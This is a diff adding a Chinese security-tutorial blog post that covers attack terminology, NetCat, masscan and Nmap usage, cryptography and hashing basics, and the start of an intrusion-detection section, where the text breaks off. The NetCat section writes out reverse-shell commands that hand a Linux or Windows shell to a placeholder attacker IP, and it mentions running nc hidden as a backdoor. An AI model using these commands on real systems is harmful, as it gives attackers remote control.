@@ -1,0 +1,700 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="utf-8">
+  
+  <title>网络与信息安全 | 技术文章</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
+  
+  
+  
+  
+  <meta name="description" content="信息安全是一门交叉学科，设计多方面的知识。信息安全研究大致可以分为基础理论研究、应用技术研究、安全管理研究等。基础理论研究包括密码研究、安全理论研究；应用技术研究包括安全实现技术、安全平台技术研究；安全管理研究包括安全标准、安全策略、安全测评等。">
+<meta property="og:type" content="article">
+<meta property="og:title" content="网络与信息安全">
+<meta property="og:url" content="https://urzou.github.io/tech-posts/2026/0504/index.html">
+<meta property="og:site_name" content="技术文章">
+<meta property="og:description" content="信息安全是一门交叉学科，设计多方面的知识。信息安全研究大致可以分为基础理论研究、应用技术研究、安全管理研究等。基础理论研究包括密码研究、安全理论研究；应用技术研究包括安全实现技术、安全平台技术研究；安全管理研究包括安全标准、安全策略、安全测评等。">
+<meta property="og:locale" content="zh_CN">
+<meta property="article:published_time" content="2026-05-04T10:16:09.000Z">
+<meta property="article:modified_time" content="2026-11-25T15:10:41.818Z">
+<meta name="twitter:card" content="summary">
+  
+  <link rel="icon" href="/tech-posts/images/logo_sail.png">
+  
+  <link href="https://fonts.googleapis.com/css?family=Open+Sans|Montserrat:700" rel="stylesheet" type="text/css">
+  <link href="https://fonts.googleapis.com/css?family=Roboto:400,300,300italic,400italic" rel="stylesheet" type="text/css">
+  <link href="//cdn.bootcss.com/font-awesome/4.6.3/css/font-awesome.min.css" rel="stylesheet">
+  <style type="text/css">
+    @font-face{font-family:futura-pt;src:url(https://use.typekit.net/af/9749f0/00000000000000000001008f/27/l?subset_id=2&fvd=n5) format("woff2");font-weight:500;font-style:normal;}
+    @font-face{font-family:futura-pt;src:url(https://use.typekit.net/af/90cf9f/000000000000000000010091/27/l?subset_id=2&fvd=n7) format("woff2");font-weight:500;font-style:normal;}
+    @font-face{font-family:futura-pt;src:url(https://use.typekit.net/af/8a5494/000000000000000000013365/27/l?subset_id=2&fvd=n4) format("woff2");font-weight:lighter;font-style:normal;}
+    @font-face{font-family:futura-pt;src:url(https://use.typekit.net/af/d337d8/000000000000000000010095/27/l?subset_id=2&fvd=i4) format("woff2");font-weight:400;font-style:italic;}</style>
+    
+  <link rel="stylesheet" id="athemes-headings-fonts-css" href="//fonts.googleapis.com/css?family=Yanone+Kaffeesatz%3A200%2C300%2C400%2C700&amp;ver=4.6.1" type="text/css" media="all">
+
+  <link rel="stylesheet" id="athemes-headings-fonts-css" href="//fonts.googleapis.com/css?family=Oswald%3A300%2C400%2C700&amp;ver=4.6.1" type="text/css" media="all">
+  
+<link rel="stylesheet" href="/tech-posts/css/style.css">
+
+
+  
+<script src="/tech-posts/js/jquery-3.1.1.min.js"></script>
+
+
+  <!-- Bootstrap core CSS -->
+  <link rel="stylesheet" href="/tech-posts/css/bootstrap.css" >
+  <link rel="stylesheet" href="/tech-posts/css/fashion.css" >
+  <link rel="stylesheet" href="/tech-posts/css/glyphs.css" >
+
+<meta name="generator" content="Hexo 7.3.0"><link rel="alternate" href="/tech-posts/atom.xml" title="技术文章" type="application/atom+xml">
+</head>
+
+
+
+  <body data-spy="scroll" data-target="#toc" data-offset="50">
+
+
+  
+
+<script>
+	//-------------------------------------------------------------------------------------
+	function switchLang(){
+	  const path = window.location.pathname;
+	  if ( path.startsWith('/zh-CN/') || path === '/zh-CN' ){
+	    //switch zh-CN to EN
+	    const newPath = path.replace(/^\/zh-CN/, ' ') || '/';
+	    window.location.href = newPath;
+	  }else{
+	    //switch EN to zh-CN
+	    window.location.href = '/zh-CN' + (path === '/' ? '/' : path);
+	  }
+	}
+	//---------------------------------------------------------------------------------------
+</script>
+
+<header id="allheader" class="site-header" role="banner" 
+   >
+  <div class="clearfix container">
+      <div class="site-branding">
+
+          <h1 class="site-title">
+            
+              <a href="/tech-posts/" title="技术文章" rel="home"> 技术文章 </a>
+            
+          </h1>
+          
+          
+            
+          <nav id="main-navigation" class="main-navigation" role="navigation">
+            <a class="nav-open">Menu</a>
+            <a class="nav-close">Close</a>
+
+            <div class="clearfix sf-menu">
+              <ul id="main-nav" class="menu sf-js-enabled sf-arrows"  style="touch-action: pan-y;">
+                    
+                      <li class="menu-item menu-item-type-custom menu-item-object-custom menu-item-home menu-item-1663" linktext="/"> <a class="" href="/tech-posts/">首页</a> </li>
+                    
+                      <li class="menu-item menu-item-type-custom menu-item-object-custom menu-item-home menu-item-1663" linktext="archives"> <a class="" href="/tech-posts/archives">归档</a> </li>
+                    
+                      <li class="menu-item menu-item-type-custom menu-item-object-custom menu-item-home menu-item-1663" linktext="categories"> <a class="" href="/tech-posts/categories">分类</a> </li>
+                    
+              </ul>
+            </div>
+          </nav>
+
+      </div>
+  </div>
+</header>
+
+
+  <div id="container">
+    <div id="wrap">
+            
+      <div id="content" class="outer">
+        
+          <section id="main" style="float:none;"><article id="post-信息安全" style="width: 66%; float:left;" class="article article-type-post" itemscope itemprop="blogPost" >
+  <div id="articleInner" class="clearfix post-1016 post type-post status-publish format-standard has-post-thumbnail hentry category-template-2 category-uncategorized tag-codex tag-edge-case tag-featured-image tag-image tag-template">
+    
+    
+      <header class="article-header">
+        
+  
+    <h1 class="thumb" class="article-title" itemprop="name">
+      网络与信息安全
+    </h1>
+  
+
+      </header>
+    
+    <div class="article-meta">
+      
+	<a href="/tech-posts/2026/0504/" class="article-date">
+	  <time datetime="2026-05-04T10:16:09.000Z" itemprop="datePublished">五月 4, 2026</time>
+	</a>
+
+      
+	<span class="ico-folder"></span>
+    <a class="article-category-link" href="/tech-posts/categories/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8/">网络安全</a>
+ 
+      
+	<span id="busuanzi_container_page_pv">
+	  本文访问量: <i id="busuanzi_value_page_pv"></i>
+	</span>
+
+    </div>
+    <div class="article-entry" itemprop="articleBody">
+      
+        <p>信息安全是一门交叉学科，设计多方面的知识。信息安全研究大致可以分为基础理论研究、应用技术研究、安全管理研究等。基础理论研究包括密码研究、安全理论研究；应用技术研究包括安全实现技术、安全平台技术研究；安全管理研究包括安全标准、安全策略、安全测评等。<span id="more"></span></p>
+<h3 id="网络安全术语"><a href="#网络安全术语" class="headerlink" title="网络安全术语"></a>网络安全术语</h3><p>0 day: 漏洞未公布；</p>
+<p>1 day: 漏洞公布，官方无补丁</p>
+<p>n day：公布漏洞，官方有补丁</p>
+<p><strong>兔杀</strong>是<strong>免杀</strong>的口误或戏称。免杀是一种网络安全技术，指通过技术手段（如修改特征码、加壳、花指令等），让病毒、木马或恶意程序躲避杀毒软件的查杀。</p>
+<h4 id="POC"><a href="#POC" class="headerlink" title="POC"></a>POC</h4><p>Proof of Concept，概念验证。</p>
+<ul>
+<li><strong>定义</strong>：一段用来<strong>证明漏洞真实存在</strong>的代码 &#x2F; 脚本。</li>
+<li><strong>核心目的</strong>：验证漏洞是否可被利用，本身不做恶意操作，只是 “证明这里有个洞”。</li>
+<li><strong>例子</strong>：写个脚本，能让目标服务器返回特定错误，证明 SQL 注入漏洞存在，但不会拿它来拿权限。</li>
+</ul>
+<h4 id="EXP"><a href="#EXP" class="headerlink" title="EXP"></a>EXP</h4><p>Exploit，漏洞利用。</p>
+<ul>
+<li><p><strong>定义</strong>：利用系统漏洞进行攻击的动作 &#x2F; 代码，是<strong>真正发起攻击的部分</strong>。</p>
+</li>
+<li><p>和 POC 的区别：</p>
+<ul>
+<li>POC &#x3D; 证明漏洞存在（验证）</li>
+<li>EXP &#x3D; 利用漏洞达成目标（攻击）</li>
+</ul>
+</li>
+<li><p>可以理解为：POC 是 “我知道这里有个洞”，EXP 是 “我要从这个洞钻进去”。</p>
+</li>
+</ul>
+<h4 id="Payload"><a href="#Payload" class="headerlink" title="Payload"></a>Payload</h4><p>有效载荷。</p>
+<ul>
+<li><strong>定义</strong>：EXP 成功执行后，<code>真正在目标系统上执行的代码 / 指令</code>，也就是你攻击的最终目的。</li>
+<li>例子：拿到服务器权限后，执行 “创建管理员账号”“上传木马”“窃取数据” 这些操作的代码，都属于 Payload。</li>
+</ul>
+<h4 id="Shellcode"><a href="#Shellcode" class="headerlink" title="Shellcode"></a>Shellcode</h4><ul>
+<li><strong>定义</strong>：Payload 的一种，专门用来在目标机器上获取Shell（命令行交互界面），因此得名 “Shell 代码”。</li>
+<li><strong>作用</strong>：执行后会在目标机器上打开一个命令行窗口，让攻击者可以远程输入指令控制目标。</li>
+<li>分两种：<ul>
+<li>正向 Shell：目标主动开放端口，攻击者连接过去。</li>
+<li>反向 Shell：目标主动连接攻击者的机器（更常用，因为不容易被防火墙拦截）。</li>
+</ul>
+</li>
+</ul>
+<h3 id="工具"><a href="#工具" class="headerlink" title="工具"></a>工具</h3><h4 id="NetCat"><a href="#NetCat" class="headerlink" title="NetCat"></a>NetCat</h4><p>NetCat (nc）是一个轻量、灵活的命令行工具，核心功能是通过 TCP&#x2F;UDP 协议读写网络数据，功能全面。它既可以做网络调试工具（端口测试、数据传输），也能做渗透工具（反弹 Shell、搭建后门）。正向shell就是服务端把shell传给客户端使用，反向shell就是客户端把命令行窗口给服务端使用。（Kali内自带）</p>
+<table>
+<thead>
+<tr>
+<th align="center">参数</th>
+<th align="center">作用</th>
+<th align="left">实际场景</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="center">-l</td>
+<td align="center">开启监听模式（作为服务端，等待连接）</td>
+<td align="left">接收反弹 Shell、搭建文件传输服务端</td>
+</tr>
+<tr>
+<td align="center">-p</td>
+<td align="center">指定本地端口</td>
+<td align="left">nc -lvp 4444：在本地 4444 端口开启监听</td>
+</tr>
+<tr>
+<td align="center">-t</td>
+<td align="center">以 telnet 形式应答</td>
+<td align="left">模拟 telnet 交互，适配老旧设备</td>
+</tr>
+<tr>
+<td align="center">-e</td>
+<td align="center">程序重定向（绑定 Shell &#x2F; 程序）</td>
+<td align="left">正向 Shell 常用，nc -lvp 4444 -e &#x2F;bin&#x2F;bash</td>
+</tr>
+<tr>
+<td align="center">-n</td>
+<td align="center">纯 IP 形式通信，不做 DNS 解析</td>
+<td align="left">内网环境使用，避免解析失败</td>
+</tr>
+<tr>
+<td align="center">-v</td>
+<td align="center">显示执行过程</td>
+<td align="left">调试用，能看到连接建立、数据传输的细节</td>
+</tr>
+<tr>
+<td align="center">-z</td>
+<td align="center">扫描模式，不进行数据交互</td>
+<td align="left">端口扫描，比如nc -zv 192.168.1.1 1-1000</td>
+</tr>
+<tr>
+<td align="center">-u</td>
+<td align="center">使用 UDP 协议传输（默认 TCP）</td>
+<td align="left">测试 UDP 端口、DNS &#x2F; 游戏服务调试</td>
+</tr>
+<tr>
+<td align="center">-w</td>
+<td align="center">设置超时时间（单位秒）</td>
+<td align="left">防止连接卡死，比如nc -w 3 192.168.1.1 80</td>
+</tr>
+<tr>
+<td align="center">-d</td>
+<td align="center">后台运行模式</td>
+<td align="left">隐藏进程，常用于搭建隐蔽后门</td>
+</tr>
+</tbody></table>
+<p>常用场景:</p>
+<p>1.端口监听 &#x2F; 连接（反弹 Shell ）<br>攻击者：<code>nc -lp 4444</code> 开启监听，等待目标主动连接<br>目标连接：</p>
+<figure class="highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta prompt_"># </span><span class="language-bash">主动连接攻击者，交出 Shell 控制权！</span></span><br><span class="line"><span class="meta prompt_">#</span><span class="language-bash">linux</span></span><br><span class="line">nc 攻击者IP 4444 -e /bin/bash</span><br><span class="line"><span class="meta prompt_">#</span><span class="language-bash">windows</span></span><br><span class="line">nc.exe 攻击者IP 4444 -e cmd.exe</span><br></pre></td></tr></table></figure>
+
+
+
+<p>2.端口扫描<br>快速探测目标开放的端口：<code>nc -zv 192.168.1.1 1-1000</code>，-z 模式不会发送数据，只会检测端口是否开放，适合做初步信息收集。</p>
+<p>3.简易文件传输<br>接收方（服务器）：<code>nc -lvp 1234 &gt; receive.txt</code><br>发送方（客户端）：<code>nc 接收方IP 1234 &lt; send.txt</code><br>无需额外工具，就能快速传文件，适合应急场景!</p>
+<h4 id="masscan"><a href="#masscan" class="headerlink" title="masscan"></a>masscan</h4><p>Kali内自带的扫描工具，有如下特点：</p>
+<ul>
+<li>极速扫描：使用异步传输，速度远超 nmap</li>
+<li>适合场景：大规模网段全端口扫描（先快速发现开放端口）</li>
+<li>工作流程：masscan 快速扫出开放端口 → nmap 详细分析服务</li>
+</ul>
+<p>基本扫描参数</p>
+<ul>
+<li><code>-p</code>: 指定扫描的端口范围。</li>
+<li><code>-P</code>: 设置目标主机的端口范围。</li>
+<li><code>-iL</code>: 从文件中读取目标 IP 地址。</li>
+</ul>
+<p>扫描速度和性能</p>
+<ul>
+<li><code>--rate</code>: 设置扫描速度（数据包&#x2F;秒）。</li>
+<li><code>--max-rate</code>: 设置最大扫描速度。</li>
+<li><code>--min-rate</code>: 设置最小扫描速度。</li>
+<li><code>--randomize-hosts</code>: 随机扫描目标主机。</li>
+</ul>
+<p>输出格式</p>
+<ul>
+<li><code>-oL</code>: 以普通文本格式输出结果。</li>
+<li><code>-oJ</code>: 以 JSON 格式输出结果。</li>
+<li><code>-oG</code>: 以 Grepable 格式输出结果。</li>
+</ul>
+<p>存活探测</p>
+<ul>
+<li><code>--ping</code>: Ping 扫描，检测存活主机。 	</li>
+<li><code>--banners</code>: 获取主机服务的横幅信息。</li>
+</ul>
+<p>基础设置</p>
+<ul>
+<li><code>--adapter</code>: 选择网络适配器。</li>
+<li><code>--router-mac</code>: 指定路由器的MAC地址。</li>
+</ul>
+<p>案例：</p>
+<p>扫描指定端口范围和 IP 范围（C 段：同网段下面的不同服务器 IP 下的 WEB 应用查询技术）</p>
+<figure class="highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">sudo masscan -p 80-90 --range 192.168.1.1-192.168.1.255</span><br></pre></td></tr></table></figure>
+
+<p>检查指定范围的主机是否存活</p>
+<figure class="highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">sudo masscan --ping --range 192.168.1.1-192.168.1.255</span><br></pre></td></tr></table></figure>
+
+<p>扫描所有端口，设置速率为 1000</p>
+<figure class="highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">masscan -p 1-65535 127.0.0.1 --rate 1000</span><br><span class="line">masscan -p 1-10000 127.0.0.1</span><br><span class="line">masscan -p 80 127.0.0.1</span><br></pre></td></tr></table></figure>
+
+<p>从文件中读取 IP 列表，输出为 JSON 格式</p>
+<figure class="highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">masscan -iL targets.txt -oJ output.json</span><br></pre></td></tr></table></figure>
+
+
+
+<h4 id="Nmap"><a href="#Nmap" class="headerlink" title="Nmap"></a>Nmap</h4><p>功能强劲的扫描工具，kali里面自带，支持端口扫描、主机探测、服务识别、系统识别。</p>
+<p>端口扫描：</p>
+<figure class="highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">nmap IP -p 1-10000</span><br><span class="line">nmap IP -p 80,3389,22,21</span><br></pre></td></tr></table></figure>
+
+<p>主机探测：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nmap -sP IP</span><br></pre></td></tr></table></figure>
+
+<p>服务版本识别：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">nmap -sV IP -p 80</span><br><span class="line">nmap -sV IP</span><br></pre></td></tr></table></figure>
+
+<p>主机系统识别：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">sudo</span> nmap -O IP</span><br></pre></td></tr></table></figure>
+
+<p>默认TCP扫描：</p>
+<figure class="highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nmap -sT IP</span><br></pre></td></tr></table></figure>
+
+<p>ARP扫描：</p>
+<figure class="highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">nmap -PR -sn IP/子网掩码</span><br><span class="line"><span class="meta prompt_"># </span><span class="language-bash">-PR: 开启ARP扫描</span></span><br><span class="line"><span class="meta prompt_"># </span><span class="language-bash">-sn：跳过端口扫描</span></span><br></pre></td></tr></table></figure>
+
+<p>使用TCP的SYN扫描：</p>
+<figure class="highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">nmap -sS ip</span><br><span class="line"><span class="meta prompt_">#</span><span class="language-bash">半开放扫描，发送SYN包，收到ACK表示端口开放，RST复位包表示关闭。</span></span><br></pre></td></tr></table></figure>
+
+<p>使用UDP扫描：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">nmap -sU IP</span><br><span class="line"><span class="comment">#发送UDP数据包，目标不响应或收到应答包表示开放，收到ICMP不可达包表示关闭。</span></span><br></pre></td></tr></table></figure>
+
+<p>使用NSE脚本进行漏洞扫描：</p>
+<figure class="highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">nmap --script vuln IP</span><br><span class="line"><span class="meta prompt_">#</span><span class="language-bash">调用nmap漏洞检测脚本库</span></span><br></pre></td></tr></table></figure>
+
+<p>结果输出格式：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">#文本格式</span></span><br><span class="line">nmap -oN x.txt IP</span><br><span class="line"><span class="comment">#XML格式</span></span><br><span class="line">nmap -oX x.xml IP</span><br><span class="line"><span class="comment">#多种格式（txt,xml,gnmap）</span></span><br><span class="line">nmap -oA x IP</span><br></pre></td></tr></table></figure>
+
+<p>最后使用Zenmap图形化和Ndiff扫描差异分析工具分析。</p>
+<p>Nessus openvas wireshark </p>
+<h3 id="密码学"><a href="#密码学" class="headerlink" title="密码学"></a>密码学</h3><p>密码学主要研究数据加密算法、消息摘要算法、数字签名算法和密钥管理。加解密密钥相同的算法称为对称算法，典型的有DES、AES等；加解密密钥不同的算法称为非对称算法，通常一个密钥公开，另一个私藏，也称公钥算法，典型算法有RSA、ECC。</p>
+<p>对明文的加密方式有两种：一种是逐位加密，成为流密码或序列密码；另一种是先对明文消息分组，再逐组加密，称为分组密码。</p>
+<p>设计密码系统的两种基本方法：混淆和扩散。混淆指让密文与密钥的关系变得复杂，即使获取的明文和密文，也无法推出密钥；扩散指让明文中的每一位影响密文中的许多位，隐蔽明文的统计特征，挫败推测出密钥的尝试。</p>
+<h4 id="数据加密"><a href="#数据加密" class="headerlink" title="数据加密"></a>数据加密</h4><p>数据加密核心是用算法+密钥把明文转成密文，防止数据泄露、篡改，算法主要分对称、非对称、哈希三类，常组合使用。例如，先用AES加密大数据，之后使用RSA&#x2F;ECC加密AES密钥，然后传输，之后使用私钥解密密钥，最后用AES解密数据。</p>
+<h5 id="对称加密"><a href="#对称加密" class="headerlink" title="对称加密"></a>对称加密</h5><p>对称加密是一种单密钥加密，特点是加解密同密钥、速度快、适合大数据，但密钥分发难。</p>
+<p><strong>1、AES</strong></p>
+<p>高级加密标准，目前最主流、最安全的对称加密算法，常用于文件、磁盘、HTTPS加密，首选AES-256。</p>
+<p>分组长度：128位<br>密钥长度：128&#x2F;192&#x2F;256位<br>安全性：极高，目前暂无有效破解<br>典型用途：HTTPS传输加密、文件磁盘加密（Zip、7z、BitLocker）、数据库加密、VPN、WIFI、蓝牙</p>
+<p><strong>2、ChaCha20</strong></p>
+<p>流加密密码，不需要硬件加速也很快，多用于移动端、IoT，代表：WireGuard VPN、SSH、TLS1.3。</p>
+<p><strong>3、SM4</strong></p>
+<p>中国国密对称加密算法，分组128位，密钥128位，安全性对标AES。</p>
+<p><strong>4、DES&#x2F;3DES</strong></p>
+<p>DES：分组长度为64b的密码算法，其中每8b有一位奇偶校验位，所以有效密钥长度为56位。该算法公开，安全性取决于密钥的保密程度，目前已被破解，不可靠。</p>
+<p>3DES：三次DES，安全性一般，速度慢，目前逐步被淘汰。</p>
+<h5 id="非对称加密"><a href="#非对称加密" class="headerlink" title="非对称加密"></a>非对称加密</h5><p>非对称加密需要两种密钥，公钥和私钥，公钥加密，私钥解密。特点是安全性高，但速度慢。常用算法有RSA、ECC。常用于HTTPS&#x2F;TLS、邮件加密、区块链签名、身份认证等场景。</p>
+<p><strong>1、RSA</strong></p>
+<p>目前最普及的非对称加密算法，基于大整数分解难题，常用长度2048&#x2F;4096位。常用于HTTPS握手、数字签名、加密对称密钥（混合加密）、身份认证。缺点是密钥越长越慢，不适合加密大文件。</p>
+<p><strong>2、ECC</strong></p>
+<p>椭圆曲线加密算法，基于有限域上椭圆曲线离散对数问题（ECDLP）。密钥长度256位，安全性等同RSA-3072bit。特点是速度快、占用小，适合手机、IoT、区块链（比特币、以太坊）。常见算法有ECIES、ElGamal、X25519、ed25519。</p>
+<p>应用场景包含：密钥交换（ECDH）、加密（ECIES）、签名（ECDSA、EdDSA 等）。<br>常见椭圆曲线：secp256r1、secp256k1、Curve25519、Edwards25519。</p>
+<p><strong>ECIES</strong></p>
+<p>椭圆曲线集成加密方案（Elliptic Curve Integrated Encryption Scheme），工业级标准 ECC 加密算法，是现在真正商用落地的 ECC 加密方案。</p>
+<p>定位：</p>
+<ul>
+<li>非对称 ECC + 对称加密 + HMAC 鉴权</li>
+<li>既能加密任意字符串 &#x2F; 二进制，又解决了 ElGamal 密文膨胀、不能直接加密消息的问题</li>
+<li>TLS、国密、区块链、物联网都在用</li>
+</ul>
+<p>核心特点：</p>
+<ol>
+<li><p>不是直接用ECC加密明文。</p>
+<p>ECC运算慢、只能加密曲线上的点；</p>
+<p>ECIES用ECC协商会话密钥 → 对称 AES 加密明文，兼顾安全和速度。</p>
+</li>
+<li><p>自带 HMAC 完整性校验，防篡改。</p>
+</li>
+<li><p>密文膨胀极小，适合业务使用。</p>
+</li>
+<li><p>比 ECC-ElGamal 更实用、生产唯一首选。</p>
+</li>
+</ol>
+<p><strong>ElGamal</strong> </p>
+<p>基于离散对数难题的非对称加密算法，ECC-ElGamal 就是把它搬到椭圆曲线上实现。</p>
+<p>（1）ECC-ElGamal 是什么？</p>
+<ul>
+<li>属于 ECC 加密体系</li>
+<li>功能：公钥加密、私钥解密</li>
+<li>安全性：和 256 位 ECC 等价 &#x3D; 3072 位 RSA</li>
+<li>特点：加密结果不唯一（同一段明文，每次加密结果不一样）</li>
+<li>缺点：密文会膨胀 2 倍（工程用得少，理论教学多）</li>
+</ul>
+<p>（2）核心原理</p>
+<p>密钥生成：</p>
+<ul>
+<li>私钥：一个随机数</li>
+<li>公钥：私钥 × 椭圆曲线基点（ECC 固定点）</li>
+</ul>
+<p>加密：</p>
+<ul>
+<li>用对方公钥生成一个临时密钥</li>
+<li>用临时密钥把明文点 “掩盖”</li>
+<li>输出两组数据：(临时公钥，密文点)</li>
+</ul>
+<p>解密：</p>
+<ul>
+<li>用自己私钥还原临时密钥</li>
+<li>解开密文得到明文点</li>
+</ul>
+<p>（3）ECC-ElGamal 优缺点</p>
+<p> 优点：</p>
+<ul>
+<li>安全强度高</li>
+<li>抗量子攻击潜力比 RSA 好</li>
+<li>同明文每次加密结果不同（安全）</li>
+</ul>
+<p> 缺点：</p>
+<ul>
+<li>密文膨胀 2 倍（不适合大文件）</li>
+<li>工程中不如 ECIES 常用</li>
+<li>不能直接加密字符串，必须映射成椭圆曲线点</li>
+</ul>
+<p><strong>EdDSA</strong></p>
+<p>Edwards25519，一种椭圆曲线数字签名算法Edwards-curve Digital Signature Algorithm (EdDSA)，基于扭曲爱德华曲线。</p>
+<p>安全强度：约128位（等效于 RSA-3072）。<br>用途：生成、验证数字签名，用于SSH密钥、Git提交签名、TLS、加密货币等场景。<br>标准：RFC 8032；SSH 中标识为 <code>ssh-ed25519</code></p>
+<p>关键优势（对比 RSA&#x2F;ECDSA）</p>
+<ul>
+<li>更快：签名 &#x2F; 验签速度显著优于RSA、ECDSA。</li>
+<li>更安全：无随机数泄露风险，抗量子攻击能力更强。</li>
+<li>更轻量：密钥短（公钥 32 字节、私钥 64 字节），适合嵌入式 &#x2F; 移动设备。</li>
+</ul>
+<p><strong>3、SM2</strong></p>
+<p>中国国密非对称算法，基于ECC改造，用于签名、密钥交换、加密。</p>
+<h4 id="哈希算法"><a href="#哈希算法" class="headerlink" title="哈希算法"></a>哈希算法</h4><p>利用哈希算法，可以将不定长的信息变为固定长度的摘要（指纹），信息的改变将引起摘要的改变，过程不可逆。因而算法常被用于检测信息是否被篡改、文件完整性校验、数字签名摘要、密码存储，典型算法有SHA-256、SM3、MD5(不可靠)。</p>
+<p>单向散列函数又称哈希函数，是将任意长度的消息M映射成一个固定长度的散列值h。它的特点是：计算哈希值容易；反推明文消息难；找到具有相同哈希值的明文难。</p>
+<p><strong>1、SHA-2家族</strong></p>
+<p>SHA-256：256位摘要，最常用。<br>SHA-512：512位摘要，更高安全。</p>
+<p>用途：密码存储（哈希加盐）、文件完整性校验、数字签名。</p>
+<p><strong>2、SHA-3家族</strong></p>
+<p>新一代安全哈希，抗碰撞性更强，目前不太普及。</p>
+<p><strong>3、Argon2</strong></p>
+<p>Argon2 是 2015 年 密码哈希竞赛 (PHC) 冠军，现代内存困难型 (Memory-Hard) 密钥推导 &#x2F; 密码哈希函数 (KDF)，设计目标：抵抗 GPU&#x2F;ASIC&#x2F;FPGA 暴力破解、侧信道攻击、彩虹表。</p>
+<p>（1）三个变种</p>
+<ul>
+<li>Argon2d：数据依赖内存访问；最强抗 GPU&#x2F;ASIC；易受侧信道攻击；适合离线 &#x2F; 本地、加密货币。</li>
+<li>Argon2i：数据独立内存访问；抗侧信道；抗 GPU 弱；适合在线服务、密码存储。</li>
+<li>Argon2id（推荐）：前半 i、后半 d 混合；兼顾抗 GPU + 抗侧信道；RFC 9106 首选，通用场景默认。</li>
+</ul>
+<p>（2）核心参数（决定安全与性能）</p>
+<ul>
+<li>p（并行度）：线程数，默认 4</li>
+<li>m（内存成本）：占用内存 (KB)，默认 65536（64MB）</li>
+<li>t（时间成本）：迭代次数，默认 2</li>
+<li>salt（盐）：随机 16 字节</li>
+<li>hash_len：输出长度，32 字节（256bit）</li>
+</ul>
+<p>（3）优点</p>
+<ul>
+<li>抗GPU极强：内存硬，GPU&#x2F;FPGA 成本陡增</li>
+<li>抗侧信道：Argon2i&#x2F;id 防护时序 &#x2F; 功耗攻击</li>
+<li>可调节：按服务器性能调 p&#x2F;m&#x2F;t</li>
+<li>无专利：公共领域 &#x2F; CC0，免费商用</li>
+<li>替代：MD5&#x2F;SHA-256（不安全）、bcrypt（内存有限）、PBKDF2（易 GPU 加速）</li>
+</ul>
+<p>（4）典型用途</p>
+<ul>
+<li>用户密码哈希存储（Web&#x2F;App 首选）</li>
+<li>密钥推导（如从密码生成加密密钥）</li>
+<li>API Key&#x2F;Token 哈希</li>
+<li>加密货币钱包密钥保护</li>
+<li>IoT &#x2F; 低功耗设备密码存储</li>
+</ul>
+<p>（5）推荐参数</p>
+<ul>
+<li>p&#x3D;4（线程）</li>
+<li>m&#x3D;65536（64MB）；金融级 131072–262144（128–256MB）</li>
+<li>t&#x3D;2；高安全 3</li>
+<li>salt&#x3D;16 字节 强随机</li>
+<li>hash_len&#x3D;32 字节</li>
+<li>算法：Argon2id</li>
+</ul>
+<p>Argon2id 是当前最安全、通用的密码哈希算法，优先替代 bcrypt&#x2F;PBKDF2。</p>
+<p><strong>4、其他算法</strong></p>
+<p>SM3：中国国密哈希算法，摘要长度256位，安全性对标SHA-256。<br>MD5：完全不安全，可碰撞伪造。<br>SHA-1：已被破解，禁止用于签名。</p>
+<h4 id="数字签名"><a href="#数字签名" class="headerlink" title="数字签名"></a>数字签名</h4><p>数字签名是消息发送者使用公钥密码算法，产生一段他人无法伪造的数字串，具有不可否认性。消息通过私钥用非对称加密算法对信息进行加密，用私钥加密的信息只能用公钥解密。它结合了非对称加密和消息摘要算法，目的是防篡改、防伪造（只有发送者有私钥）、防抵赖（别人无法伪造你的签名）。</p>
+<p>由于非对称算法加解密速度慢，通常先哈希算法对原文计算消息摘要，再用非对称算法的私钥对摘要进行加密获得数字签名，然后把原文和签名发出去，接收方用公钥解密签名，得到摘要后，自己对原文算新的摘要，对比两个摘要是否一致。</p>
+<p>数字证书：一段包括用户信息、用户公钥信息以及身份验证机构数字签名的数据。<br>CA：认证中心，数字证书的申请和签发机构，为公开密钥的用户名称发放证书。<br>RA：注册审批机构，负责证书申请者的信息录入、审核、发放和管理。</p>
+<h3 id="入侵检测技术"><a href="#入侵检测技术" class="headerlink" title="入侵检测技术"></a>入侵检测技术</h3><p>入侵检测通过入侵检测系统（IDS）实时监控网络、主机，发现攻击、异常行为并报警。与防火墙不同，IDS主要进行检测、告警和记录，不直接阻断。目前的设备基本都是检测与阻断一体，结合IDS+入侵防御IPS。</p>
+<p><strong>IDS主要分为两类</strong>：</p>
+<p>1、基于网络的入侵检测NIDS</p>
